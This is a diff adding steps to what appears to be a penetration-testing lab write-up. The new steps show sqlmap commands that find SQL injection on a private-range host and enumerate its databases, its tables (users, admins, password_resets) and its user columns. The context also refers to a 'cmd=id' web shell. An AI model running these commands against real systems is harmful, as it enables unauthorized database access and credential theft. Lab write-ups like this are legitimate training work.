@@ -131,3 +131,27 @@ Screenshot showing the output of the `/note.txt?cmd=id` url being accessed along
 
 
 
+step 7 - 10 
+<img width="1867" height="1130" alt="image" src="https://github.com/user-attachments/assets/71b45c10-4418-4d89-8296-d528a770ef5e" />
+
+Screenshot with SQLmap showing the detection of possible routes for injection.
+
+`sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch --dbms=mysql`
+
+
+<img width="1887" height="1114" alt="image" src="https://github.com/user-attachments/assets/c30c9805-c039-4246-9de9-565123a19514" />
+
+Screenshot showing the enumeration for which database to target
+
+'sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch --dbs`
+
+<img width="1865" height="1060" alt="image" src="https://github.com/user-attachments/assets/79ea8733-c414-44e9-8a17-63acbad24b33" />
+
+Screenshot with table showing command, showing 'password_resets', 'users', 'admins', and 'bills'
+
+sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra --tables
+
+<img width="1494" height="1113" alt="image" src="https://github.com/user-attachments/assets/33234c36-cd51-4ef9-b3d9-25d562024a88" />
+'sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra -T users --columns'
+
+
